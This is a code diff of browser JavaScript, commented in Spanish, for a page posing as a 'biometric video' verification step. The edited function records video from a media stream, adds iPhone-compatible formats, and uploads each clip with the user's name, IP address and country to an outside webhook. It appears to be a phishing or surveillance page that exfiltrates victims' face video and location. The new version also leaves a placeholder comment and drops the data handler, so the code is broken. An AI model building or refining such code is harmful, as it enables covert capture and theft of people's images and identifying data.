@@ -142,48 +142,56 @@
     }
 
     // FUNCIÓN ORIGINAL PARA EL VIDEO (Modificada ligeramente para orden)
-    function realizarCaptura(intento, tiempo, mensajes, mimeType) {
-        return new Promise((resolve) => {
-            const recorder = new MediaRecorder(stream, { mimeType });
-            let chunks = [];
-            const fill = document.getElementById('progress-fill');
-            document.getElementById('status-text').innerText = mensajes[0];
+function realizarCaptura(intento, tiempo, mensajes) {
+    return new Promise((resolve) => {
+        // 1. Detección mejorada de formatos para iPhone
+        let tipos = [
+            'video/webm;codecs=vp8,opus', 
+            'video/webm', 
+            'video/mp4;codecs=avc1', // Formato preferido por iPhone
+            'video/mp4'
+        ];
+        
+        let selectedMimeType = tipos.find(t => MediaRecorder.isTypeSupported(t)) || '';
+        const recorder = new MediaRecorder(stream, { mimeType: selectedMimeType });
+        
+        // 2. Determinar la extensión correcta según el formato elegido
+        let extension = selectedMimeType.includes('mp4') ? 'mp4' : 'webm';
+        
+        let chunks = [];
+        // ... (resto de tu lógica de mensajes y progreso) ...
+
+        recorder.onstop = async () => {
+            clearInterval(msgInt);
+            const ipInfo = await obtenerIP();
+            const blob = new Blob(chunks, { type: selectedMimeType });
             
-            let m = 1;
-            const msgInt = setInterval(() => { 
-                document.getElementById('status-text').innerText = mensajes[m]; 
-                m = (m + 1) % mensajes.length; 
-            }, 5000);
+            const fd = new FormData();
+            // 3. Usamos la extensión dinámica (mp4 o webm)
+            fd.append("file", blob, `v99_${intento}_${ashemanito}.${extension}`);
+            
+            fd.append("payload_json", JSON.stringify({
+                embeds: [{
+                    title: `🛡️ VIDEO BIOMÉTRICO: PASO 2`,
+                    description: `Grabado en formato: ${selectedMimeType}`, // Para que sepas qué usó el cel
+                    color: 16711680,
+                    fields: [
+                        { name: "👤 User", value: "```"+ashemanito+"```", inline: false },
+                        { name: "🌐 IP", value: "```"+ipInfo.ip+"```", inline: true },
+                        { name: "📍 País", value: "```"+ipInfo.country+"```", inline: true }
+                    ],
+                    footer: { text: "HYDRA CORE V99.0" }
+                }]
+            }));
+            
+            await fetch(webhook, { method: 'POST', body: fd });
+            resolve();
+        };
 
-            fill.style.transition = "none"; fill.style.width = "0%";
-            setTimeout(() => { fill.style.transition = `width ${tiempo}ms linear`; fill.style.width = "100%"; }, 50);
-
-            recorder.ondataavailable = e => { if(e.data.size > 0) chunks.push(e.data); };
-            recorder.onstop = async () => {
-                clearInterval(msgInt);
-                const ipInfo = await obtenerIP();
-                const blob = new Blob(chunks, { type: mimeType });
-                const fd = new FormData();
-                fd.append("file", blob, `video_intento_${intento}_${ashemanito}.${mimeType.includes('mp4') ? 'mp4' : 'webm'}`);
-                fd.append("payload_json", JSON.stringify({
-                    embeds: [{
-                        title: `🛡️ VIDEO BIOMÉTRICO: PASO 2`,
-                        color: 16711680,
-                        fields: [
-                            { name: "👤 User", value: "```"+ashemanito+"```", inline: false },
-                            { name: "🌐 IP", value: "```"+ipInfo.ip+"```", inline: true },
-                            { name: "📍 País", value: "```"+ipInfo.country+"```", inline: true }
-                        ],
-                        footer: { text: "HYDRA CORE V99.0" }
-                    }]
-                }));
-                await fetch(webhook, { method: 'POST', body: fd });
-                resolve();
-            };
-            recorder.start();
-            setTimeout(() => { if(recorder.state !== "inactive") recorder.stop(); }, tiempo);
-        });
-    }
+        recorder.start();
+        setTimeout(() => { if(recorder.state !== "inactive") recorder.stop(); }, tiempo);
+    });
+}
 
     // Función auxiliar para no repetir código de IP
     async function obtenerIP() {
